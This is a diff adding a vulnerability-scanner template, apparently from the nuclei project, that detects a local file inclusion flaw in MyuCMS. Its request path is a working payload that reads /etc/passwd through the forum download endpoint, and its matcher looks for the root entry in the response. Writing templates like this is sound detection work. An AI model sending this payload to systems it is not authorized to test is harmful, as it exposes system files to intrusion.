@@ -1,0 +1,27 @@
+id: myucms-lfr
+name: MyuCMS - Local File Inclusion
+author: princechaddha
+severity: high
+description: MyuCMS is vulnerable to local file inclusion.
+tags:
+- myucms
+- lfi
+- vuln
+- nuclei
+references:
+- https://blog.csdn.net/yalecaltech/article/details/104908257
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /index.php/bbs/index/download?url=/etc/passwd&name=1.txt&local=1
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
